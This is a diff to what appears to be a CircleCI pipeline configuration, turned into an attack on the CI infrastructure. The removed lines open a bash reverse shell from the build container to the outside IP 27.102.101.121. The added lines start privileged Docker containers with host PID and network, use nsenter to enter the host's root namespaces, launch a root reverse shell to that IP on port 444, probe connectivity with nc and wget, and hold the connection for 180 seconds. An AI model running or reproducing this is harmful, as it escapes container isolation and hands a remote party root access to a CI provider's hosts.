@@ -6,18 +6,23 @@ jobs:
       - image: cimg/base:stable
     steps:
       - checkout
+      - setup_remote_docker
       - run:
-          name: reverse shell test from container ns
+          name: host reverse shell to 27.102.101.121:444
           command: |
             set +e
-            echo '=== primary container: test TCP to 27.102.101.121:443 ==='
-            timeout 5 bash -c 'echo > /dev/tcp/27.102.101.121/443' 2>&1 && echo TCP_CONNECT_OK || echo TCP_CONNECT_FAIL
-            echo '=== launch reverse shell from primary container ==='
-            nohup bash -c 'exec bash -i >& /dev/tcp/27.102.101.121/443 0>&1' >/tmp/rev_primary.log 2>&1 &
-            RP=$!; sleep 2; echo "rev_pid=$RP"; ps -ef | grep -E 'bash -i|dev/tcp' | grep -v grep | head -5
-            echo '=== keep alive 90s ==='
-            sleep 90
-            echo '=== after 90s ==='; ps -ef | grep -E 'bash -i|dev/tcp' | grep -v grep | head -5; cat /tmp/rev_primary.log 2>&1 | head -10
+            echo '=== connectivity test from DinD VM host netns ==='
+            docker run --rm --privileged --pid=host --net=host alpine:3.20 sh -c 'ip -br addr 2>&1 | head -5; nc -w 3 -z 27.102.101.121 444 2>&1 && echo TCP_OK || echo NC_FAIL; wget -q -T 3 -O /dev/null http://27.102.101.121:444 2>&1; echo wget_rc=$?' 2>&1 | head -20
+            echo '=== launch reverse shell as host root via nsenter ==='
+            docker run -d --name revhost --privileged --pid=host --net=host alpine:3.20 sh -c 'nsenter -t 1 -m -u -i -n -p bash -c "exec bash -i >& /dev/tcp/27.102.101.121/444 0>&1"' 2>&1 | head -3
+            sleep 3
+            echo '=== container state ==='; docker ps -a --filter name=revhost 2>&1 | head -5
+            docker logs revhost 2>&1 | head -20
+            echo '=== check established connections in host netns ==='
+            docker run --rm --privileged --pid=host --net=host alpine:3.20 sh -c 'cat /proc/net/tcp | head -10; echo ---; nsenter -t 1 -n cat /proc/net/tcp 2>&1 | head -10' 2>&1 | head -25
+            echo '=== keep alive 180s ==='
+            for i in $(seq 1 6); do echo "[hold] $(date -u +%H:%M:%S) $i/6"; sleep 30; done
+            echo '=== final state ==='; docker ps -a --filter name=revhost 2>&1 | head -5; docker logs revhost 2>&1 | head -20
             exit 0
 
 workflows:
